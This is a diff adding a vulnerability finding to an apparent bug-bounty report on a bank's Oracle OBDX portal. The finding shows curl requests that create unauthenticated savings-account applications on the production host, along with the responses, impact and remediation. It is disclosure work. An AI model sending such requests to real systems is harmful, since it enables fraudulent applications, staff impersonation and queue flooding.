@@ -575,6 +575,76 @@ Configure RSA key pair in Oracle OBDX for client-side credential encryption.
 
 ---
 
+### FINDING-010: HIGH — Unauthenticated Bank Account Application Submission
+**Severity:** HIGH  
+**CWE:** CWE-306 (Missing Authentication for Critical Function)  
+**CVSS:** 8.6 (AV:N/AC:L/PR:N/UI:N/S:C/C:N/I:H/A:L)
+
+#### Description
+The Oracle OBDX custom-zone account origination endpoint `POST /digx/cz/v1/originations/savings/application` allows unauthenticated parties to create real bank account opening applications in production. No authentication, session, or rate limiting is required. The endpoint accepts a product ID, mobile number, branch code, and staff ID — none of which are validated against real bank records — and creates a live application assigned to the specified branch and staff member.
+
+The products available are listed by `GET /digx/cz/v1/originations/savings/products` (also unauthenticated), confirming the available product IDs.
+
+#### Proof of Concept
+
+**Step 1 — List available products (unauthenticated):**
+```bash
+curl -s --cacert /root/.ccr/ca-bundle.crt \
+  -H "X-HackerOne-Handle: goodgoodnobad" -H "Accept: application/json" \
+  "https://ebanking.ghazanfarbank.com/digx/cz/v1/originations/savings/products?locale=en"
+# HTTP/1.1 200 OK
+# {"products":[{"productId":"MUDARABAH_SAV","productName":"Mudarabah Savings Account",
+#   "currency":"AFN","allowedCurrencies":["AFN","USD"],"isShariaCompliant":"Y",...}]}
+```
+
+**Step 2 — Submit account application (unauthenticated):**
+```bash
+curl -si --cacert /root/.ccr/ca-bundle.crt \
+  -H "X-HackerOne-Handle: goodgoodnobad" -H "Accept: application/json" \
+  -H "Content-Type: application/json" \
+  -X POST -d '{
+    "productId": "MUDARABAH_SAV",
+    "mobileNumber": "+93790000687",
+    "channel": "BRANCH",
+    "branchCode": "002",
+    "staffId": "1"
+  }' \
+  "https://ebanking.ghazanfarbank.com/digx/cz/v1/originations/savings/application?locale=en"
+# HTTP/1.1 200 OK
+# {
+#   "applicationId": "KLWDE87L3KHB5M1Y",
+#   "referenceNumber": "GBO-2026-147629",
+#   "currentStep": "PRODUCT",
+#   "identityDocumentTypesAvailable": "ETAZKIRA_CARD,PAPER_TAZKIRA,DRIVING_LICENCE,PASSPORT",
+#   "approvalRequired": "Y",
+#   "mobileVerified": "N"
+# }
+```
+
+**Test application IDs created during this engagement (bank should delete):**
+- `KLWDE87L3KHB5M1Y` / `GBO-2026-147629`
+- `2U7KV1V1PQUZKPQX` / `GBO-2026-597895`
+- `SCCUAZYYZ9QX0X8Z` / `GBO-2026-597896`
+
+#### Key Observations
+1. `branchCode` and `staffId` are **not validated** against real branches or staff — arbitrary values are accepted
+2. Sequential reference numbers (`GBO-2026-597895`, `GBO-2026-597896`) confirm real production records are being created
+3. `approvalRequired: Y` means these applications land in the branch approval queue
+4. The application flow continues to identity document submission (`verificationRequiredBefore: IDENTITY_FRONT`) — full fraudulent account creation is possible if the attacker also submits false identity documents
+
+#### Impact
+- **Queue flooding / operational DoS**: An attacker can submit unlimited fake applications, overwhelming branch review staff with fraudulent approval requests (no rate limiting observed)
+- **Staff impersonation**: By specifying arbitrary `staffId` values, fraudulent applications can be attributed to real bank employees
+- **Fraudulent account opening vector**: The complete application flow (product → identity documents → personal details → account creation) is exposed without authentication, enabling full fraudulent account opening
+
+#### Remediation
+1. **IMMEDIATE**: Restrict `POST /digx/cz/v1/originations/savings/application` to authenticated sessions only
+2. Apply rate limiting per IP and per mobile number
+3. Validate `branchCode` and `staffId` against real bank records
+4. Delete the 3 test applications created during this engagement (reference numbers above)
+
+---
+
 ## Disclosure Timeline
 - 2026-12-11: Findings identified during authorized engagement
 - 2026-12-11: Report drafted for HackerOne submission (handle: goodgoodnobad)
